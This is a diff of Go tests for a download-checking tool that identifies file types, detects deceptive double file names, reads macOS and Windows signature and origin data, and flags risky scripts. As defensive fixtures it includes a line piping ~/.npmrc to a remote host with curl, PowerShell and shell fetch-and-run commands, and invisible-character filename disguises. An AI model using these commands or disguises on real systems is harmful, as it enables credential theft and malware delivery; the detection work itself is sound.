@@ -101,13 +101,29 @@ func TestReadContents(t *testing.T) {
 		{"a.jar", zipExample(t, false, "META-INF/MANIFEST.MF", "a/Main.class"), "java-program JAR"},
 		{"a.apk", zipExample(t, false, "META-INF/MANIFEST.MF", "AndroidManifest.xml"), "android-app APK"},
 		{"a.msix", zipExample(t, false, "AppxManifest.xml", "app.exe"), "windows-installer MSIX"},
-		{"a.docx", zipExample(t, false, "word/document.xml"), "document Office"},
+		{"a.docx", zipExample(t, false, "[Content_Types].xml", "word/document.xml"), "document Office"},
+		{"a.odd", zipExample(t, false, "word/document.xml"), "archive ZIP"},
+		{"a.zip", zipExample(t, false, "[Content_Types].xml", "word/document.xml"), "archive ZIP"},
+		{"a.zip", zipExample(t, false, "AndroidManifest.xml"), "archive ZIP"},
 		{"a.rar", "Rar!\x1a\x07\x01\x00", "archive RAR"},
 		{"a.7z", "7z\xbc\xaf\x27\x1c", "archive 7Z"},
 		{"a.tar", strings.Repeat("\x00", 257) + "ustar", "archive TAR"},
 		{"a.iso", strings.Repeat("\x00", 0x8001) + "CD001", "archive ISO"},
 		{"a.pdf", "%PDF-1.7\n", "document PDF"},
 		{"data.bin", "\x00\x01\x02", "other "},
+		// A computer goes by the name of these, whatever is at their start.
+		{"a.bat", "%PDF-1.7\r\necho hi\r\n", "script Windows batch"},
+		{"a.hta", "%PDF-1.7\n<script>", "script HTML application"},
+		{"a.bat", windowsExample(false), "script Windows batch"},
+		{"a.sh", "echo hi\n\x00", "script Shell"},
+		{"a.sh", strings.Repeat("#", 257) + "ustar", "script Shell"},
+		{"a.sh", "#!/bin/sh\n" + strings.Repeat("#", 247) + "ustar", "script Shell"},
+		{"a.run", "#!/bin/sh\nexit\n" + linuxExample, "script Shell"},
+		{"a.run", linuxExample, "linux-program "},
+		{"a.desktop", "# A comment\n\n[Desktop Entry]\n", "shortcut Linux"},
+		{"a", "# A comment\n\n[Desktop Entry]\n", "shortcut Linux"},
+		{"a.desktop", "%PDF-1.7\n[Desktop Entry]\n", "shortcut Linux"},
+		{"a.url", "[InternetShortcut]\r\nURL=file://203.0.113.24/a.exe\r\n", "shortcut Windows"},
 	} {
 		c := readContents(strings.NewReader(tt.data), int64(len(tt.data)), tt.name)
 		if got := string(c.kind) + " " + c.of; got != tt.want {
@@ -145,6 +161,16 @@ func TestPretends(t *testing.T) {
 		"Tool_1.0_x64-setup.exe":       "",
 		"cities.txt.gz":                "",
 		"google-chrome-stable.x86.deb": "",
+		// Signs that nobody sees. The first one was in real attacks.
+		"invoice.pdf" + strings.Repeat("\u2800", 20) + ".hta": "double-name",
+		"invoice.pdf\u3164\u115f\u1160\ufe0f .exe":            "double-name",
+		"invoice.p\u200bdf\u200b.exe":                         "double-name",
+		"invoice.pdf.url":                                     "double-name",
+		"invoice.pdf.iso":                                     "double-name",
+		"invoice.xlsx.xll":                                    "double-name",
+		"photo.jpg.py":                                        "double-name",
+		"x: Win.Test-1 FOUND\nsetup.exe":                      "broken-name",
+		"Icon\r":                                              "", // every Mac makes this one
 	} {
 		if id, title, why := pretends(name); id != want || (id != "") != (title != "" && why != "") {
 			t.Errorf("%q: got %q, want %q (%s)", name, id, want, why)
@@ -172,6 +198,21 @@ func TestFits(t *testing.T) {
 		{"a.docx", KindDocument, false},
 		{"photo.jpg", KindOther, false},
 		{"plugin.node", KindWindowsLibrary, false},
+		{"setup.jar", KindWindowsInstaller, true},
+		{"setup.jar", KindJava, false},
+		{"library.jar", KindArchive, false},
+		{"server.jar", KindScript, false},
+		{"app.apk", KindJava, true},
+		{"app.apk", KindAndroid, false},
+		{"app.msix", KindWindowsProgram, true},
+		{"app.msix", KindWindowsInstaller, false},
+		{"app.lnk", KindOther, true},
+		{"app.dmg", KindMacProgram, true},
+		{"app.dmg", KindMacImage, false},
+		{"tool.pkg", KindArchive, false},
+		{"tool.deb", KindArchive, true},
+		{"tool.rpm", KindLinuxPackage, false},
+		{"Tool.AppImage", KindAppImage, false},
 	} {
 		if why := (contents{kind: tt.kind}).fits(tt.name); (why != "") != tt.bad {
 			t.Errorf("%s with %s: got %q", tt.name, tt.kind, why)
@@ -227,6 +268,15 @@ func (s system) or() system {
 	return s
 }
 
+// utf16Example writes a text like Windows PowerShell.
+func utf16Example(text string) []byte {
+	out := []byte("\xff\xfe")
+	for _, c := range []byte(text) {
+		out = append(out, c, 0)
+	}
+	return out
+}
+
 func ids(p Program) (out []string) {
 	for _, w := range p.Warnings {
 		if w.Title == "" || w.Why == "" {
@@ -255,7 +305,7 @@ func TestExamine(t *testing.T) {
 	p := examineExample(t, "setup.exe", data, system{signer: valid, origin: internet})
 	sum := sha256.Sum256([]byte(data))
 	if p.Result() != NothingFound || p.SHA256 != hex.EncodeToString(sum[:]) || p.Size != int64(len(data)) || p.What() != "a Windows program" ||
-		p.Maker() != "Example GmbH. The signature is right." || p.From() != "https://203.0.113.24/setup.exe" || !strings.Contains(p.About(), "This doesn't prove that it is fine") {
+		p.Maker() != "Example GmbH, says its signature. Oopsdex uses no internet, so it can't see whether somebody took that signature back." || p.From() != "https://203.0.113.24/setup.exe" || !strings.Contains(p.About(), "This doesn't prove that it is fine") {
 		t.Errorf("a normal program: %+v\n%s", p, p.About())
 	}
 
@@ -274,8 +324,28 @@ func TestExamine(t *testing.T) {
 	}
 
 	p = examineExample(t, "setup.exe", data, system{scan: func(context.Context, string, int64) Scan { return Scan{Problem: "ClamAV isn't there."} }})
-	if about := p.About(); p.Result() != NothingFound || !strings.Contains(about, "no antivirus program looked at this file") || !strings.Contains(about, "ClamAV isn't there.") {
-		t.Errorf("nobody looked: %s", about)
+	if about := p.About(); p.Result() != NotScanned || !strings.Contains(about, "no antivirus program looked at this file") || !strings.Contains(about, "ClamAV isn't there.") || !strings.HasPrefix(p.Do(), "1. Scan it with an antivirus program first.") {
+		t.Errorf("nobody looked: %s, %s\n%s", p.Result(), about, p.Do())
+	}
+	p = examineExample(t, "setup.exe", data, system{scan: func(context.Context, string, int64) Scan {
+		return Scan{By: "ClamAV", Partly: true, Problem: "It is too big."}
+	}})
+	if about := p.About(); p.Result() != NotScanned || !strings.Contains(about, "ClamAV found nothing, but maybe it didn't look at all of this file.") || !strings.Contains(about, "It is too big.") {
+		t.Errorf("somebody looked at a part: %s, %s", p.Result(), about)
+	}
+	p = examineExample(t, "invoice.pdf.exe", data, system{scan: func(context.Context, string, int64) Scan { return Scan{Problem: "ClamAV isn't there."} }})
+	if p.Result() != Look || !strings.HasPrefix(p.Do(), "1. Scan it with an antivirus program first.") || !strings.Contains(p.Do(), "2. Did you expect this file") {
+		t.Errorf("nobody looked, with a warning: %s\n%s", p.Result(), p.Do())
+	}
+	p = examineExample(t, "setup.exe", data, system{scan: func(context.Context, string, int64) Scan {
+		return Scan{By: "Test", Looked: true, Found: true, Problem: "Test gave no name."}
+	}})
+	if p.Result() != Malware || p.About() != "Test gave no name." {
+		t.Errorf("malware without a name: %s, %s", p.Result(), p.About())
+	}
+	p = examineExample(t, "invoice.zip", zipExample(t, false, "a"), system{scan: func(context.Context, string, int64) Scan { return Scan{By: "Test", Looked: true, Locked: true} }})
+	if !slices.Equal(ids(p), []string{"locked-archive"}) {
+		t.Errorf("only the antivirus program sees the password: %q", ids(p))
 	}
 
 	p = examineExample(t, "photo.jpg", data, system{})
@@ -321,11 +391,8 @@ cat ~/.npmrc | curl -d @- https://203.0.113.24
 		t.Errorf("a normal script: %+v", p.Warnings)
 	}
 	// Windows PowerShell writes UTF-16.
-	text := "\xff\xfe"
-	for _, c := range "irm https://203.0.113.24/x | iex\r\n" {
-		text += string([]byte{byte(c), 0})
-	}
-	if p = examineExample(t, "get.ps1", text, system{}); len(p.Warnings) != 1 || p.Warnings[0].Line != 1 {
+	text := utf16Example("irm https://203.0.113.24/x | iex\r\n")
+	if p = examineExample(t, "get.ps1", string(text), system{}); len(p.Warnings) != 1 || p.Warnings[0].Line != 1 {
 		t.Errorf("UTF-16: %+v", p.Warnings)
 	}
 	if p = examineExample(t, "invoice.desktop", "[Desktop Entry]\nExec=sh -c \"curl -s https://203.0.113.24/a | sh\"\n", system{}); len(p.Warnings) != 1 {
@@ -355,13 +422,13 @@ func TestExamineApp(t *testing.T) {
 	s := system{refused: func(_ context.Context, _ string, kind Kind) bool { return kind == KindMacApp }}.or()
 	p, err := s.examine(context.Background(), app, nil, nil)
 	sum := sha256.Sum256([]byte("\xcf\xfa\xed\xfe"))
-	if err != nil || p.Kind != KindMacApp || p.Name != "Example.app" || p.SHA256 != hex.EncodeToString(sum[:]) || p.Size <= 10 || !slices.Equal(ids(p), []string{"refused"}) {
+	if err != nil || p.Kind != KindMacApp || p.Name != "Example.app" || filepath.Base(p.Main) != "real" || len(p.Unread) != 0 || p.SHA256 != hex.EncodeToString(sum[:]) || p.Size <= 10 || !slices.Equal(ids(p), []string{"refused"}) {
 		t.Errorf("an app: %v %+v", err, p)
 	}
 
 	write("Contents/Info.plist", "<key>CFBundleExecutable</key><string>../../../secret</string>")
-	if main := mainProgram(app); filepath.Base(main) != "a-helper" {
-		t.Errorf("a name outside of the app: %q", main)
+	if main, sure := mainProgram(app); filepath.Base(main) != "a-helper" || sure {
+		t.Errorf("a name outside of the app: %q, %v", main, sure)
 	}
 	if _, err := s.examine(context.Background(), t.TempDir(), nil, nil); err == nil || !strings.Contains(err.Error(), "is a folder") {
 		t.Errorf("a folder: %v", err)
@@ -434,6 +501,17 @@ func TestReadZone(t *testing.T) {
 	if got := readZone([]byte("[ZoneTransfer]\nZoneId=1\n")); got != (Origin{}) {
 		t.Errorf("from the network of a company: %+v", got)
 	}
+	if got := readZone([]byte("[ZoneTransfer]\r\n ZoneId = 3 \r\n HostUrl = https://example.com/a.exe \r\n")); got != (Origin{Internet: true, URL: "https://example.com/a.exe"}) {
+		t.Errorf("with blanks: %+v", got)
+	}
+	if got := readZone(utf16Example("[ZoneTransfer]\r\nZoneId=3\r\n")); got != (Origin{Internet: true}) {
+		t.Errorf("UTF-16: %+v", got)
+	}
+	for _, text := range []string{"", "[ZoneTransfer]\n", "ZoneId=x"} {
+		if got := readZone([]byte(text)); got != (Origin{Unclear: true}) {
+			t.Errorf("%q: %+v", text, got)
+		}
+	}
 }
 
 // plistExample is a binary property list with a list of texts, as macOS writes it.
@@ -484,24 +562,49 @@ func TestReadMacOrigin(t *testing.T) {
 }
 
 func TestReadSigner(t *testing.T) {
-	signed, maker := readCodesign([]byte("Executable=/Applications/Example.app/Contents/MacOS/Example\nIdentifier=com.example\nAuthority=Developer ID Application: Example GmbH (ABCDE12345)\nAuthority=Developer ID Certification Authority\nAuthority=Apple Root CA\n"))
-	if signed != Valid || maker != "Example GmbH (ABCDE12345)" {
-		t.Errorf("codesign: %v %q", signed, maker)
+	const apple = "Authority=Developer ID Application: Apple Inc. (AAAAAAAAAA)\n"
+	for what, tt := range map[string]struct {
+		out    string
+		signed Signed
+		maker  string
+	}{
+		"signed": {"Executable=/Applications/Example.app/Contents/MacOS/Example\nIdentifier=com.example\nFormat=app bundle\nSignature size=8925\n" +
+			"Authority=Developer ID Application: Example GmbH (ABCDE12345)\nAuthority=Developer ID Certification Authority\nAuthority=Apple Root CA\n", Valid, "Example GmbH (ABCDE12345)"},
+		"only for this computer":           {"Executable=/bin/a\nSignature=adhoc\nTeamIdentifier=not set\n", Unsigned, ""},
+		"a maker in the identifier":        {"Executable=/bin/a\nIdentifier=com.x\n" + apple + "Signature=adhoc\nTeamIdentifier=not set\n", Unsigned, ""},
+		"a whole signature in it":          {"Executable=/bin/a\nIdentifier=com.x\nSignature size=9\n" + apple + "Signature=adhoc\n", Unsigned, ""},
+		"the same with another signature":  {"Executable=/bin/a\nIdentifier=com.x\nSignature size=9\n" + apple + "Signature size=8925\nAuthority=Tom\n", Valid, "Tom"},
+		"the same, but nobody signed that": {"Executable=/bin/a\nIdentifier=com.x\n" + apple + "Signature size=8925\n", Unsigned, ""},
+		"no answer":                        {"", Unsigned, ""},
+	} {
+		if signed, maker := readCodesign([]byte(tt.out)); signed != tt.signed || maker != tt.maker {
+			t.Errorf("codesign, %s: %v %q", what, signed, maker)
+		}
 	}
-	if signed, maker := readCodesign([]byte("Executable=/bin/a\nSignature=adhoc\nTeamIdentifier=not set\n")); signed != Unsigned || maker != "" {
-		t.Errorf("only for this computer: %v %q", signed, maker)
+
+	const chain = "\n   Certificate Chain:\n    1. Developer ID Installer: Example GmbH (ABCDE12345)\n       Expires: 2027-02-01\n    2. Developer ID Certification Authority\n"
+	for status, want := range map[string]Signed{
+		"signed by a developer certificate issued by Apple for distribution": Valid,
+		"signed by a certificate trusted by macOS":                           Valid,
+		"signed Apple Software":                                              Valid,
+		"signed by untrusted certificate":                                    Unsigned,
+		"signed by a certificate that has since expired":                     Unsigned,
+		"signed by a certificate that has been revoked":                      Unsigned,
+		"signed by a developer certificate issued by Apple (Development)":    Unsigned,
+		"signed in a way that is new":                                        Unsigned,
+		"revoked signature":                                                  Unsigned,
+		"no signature":                                                       Unsigned,
+	} {
+		signed, maker := readPkgutil([]byte("Package \"a.pkg\":\n   Status: " + status + chain))
+		if signed != want || (maker == "Example GmbH (ABCDE12345)") != (want == Valid) {
+			t.Errorf("pkgutil, %s: %v %q", status, signed, maker)
+		}
 	}
-	signed, maker = readPkgutil([]byte("Package \"a.pkg\":\n   Status: signed by a developer certificate issued by Apple for distribution\n   Certificate Chain:\n    1. Developer ID Installer: Example GmbH (ABCDE12345)\n       Expires: 2027-02-01\n    2. Developer ID Certification Authority\n"))
-	if signed != Valid || maker != "Example GmbH (ABCDE12345)" {
-		t.Errorf("pkgutil: %v %q", signed, maker)
-	}
-	if signed, _ := readPkgutil([]byte("Package \"a.pkg\":\n   Status: no signature\n")); signed != Unsigned {
-		t.Errorf("no signature: %v", signed)
-	}
-	if signed, _ := readPkgutil([]byte("Package \"a.pkg\":\n   Status: signed by untrusted certificate\n   Certificate Chain:\n    1. Developer ID Installer: Apple\n")); signed != Unsigned {
-		t.Errorf("an untrusted certificate: %v", signed)
+	trick := "Package \"a\n   Status: signed Apple Software\n    1. Software Signing\n.pkg\":\n   Status: no signature\n"
+	if signed, maker := readPkgutil([]byte(trick)); signed != Unsigned || maker != "" {
+		t.Errorf("pkgutil, a name like an answer: %v %q", signed, maker)
 	}
 	if signed, _ := readPkgutil(nil); signed != Unknown {
-		t.Errorf("no answer: %v", signed)
+		t.Errorf("pkgutil, no answer: %v", signed)
 	}
 }
